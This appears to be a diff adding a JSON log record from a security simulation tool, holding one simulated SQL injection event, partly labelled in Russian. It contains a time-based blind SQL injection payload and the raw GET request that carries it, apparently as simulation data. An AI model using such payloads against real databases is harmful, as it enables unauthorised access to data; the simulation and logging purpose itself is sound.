@@ -1,0 +1,13 @@
+[
+  {
+    "id": "SIM-FQ95M",
+    "timestamp": "2026-07-13T05:18:05.848Z",
+    "eventType": "Simulation: SQL Injection (Взлом Баз Данных)",
+    "target": "https://api.target.com",
+    "payload": "admin' AND (SELECT SLEEP(10)) --",
+    "status": "Triggered",
+    "response": "Executed Successfully",
+    "rawRequest": "GET /?id=admin'%20AND%20(SELECT%20SLEEP(10))%20-- HTTP/1.1\nHost: localhost",
+    "rawResponse": "HTTP/1.1 200 OK\nContent-Type: text/plain\n\n[INFO] Выполнение симуляции завершено."
+  }
+]
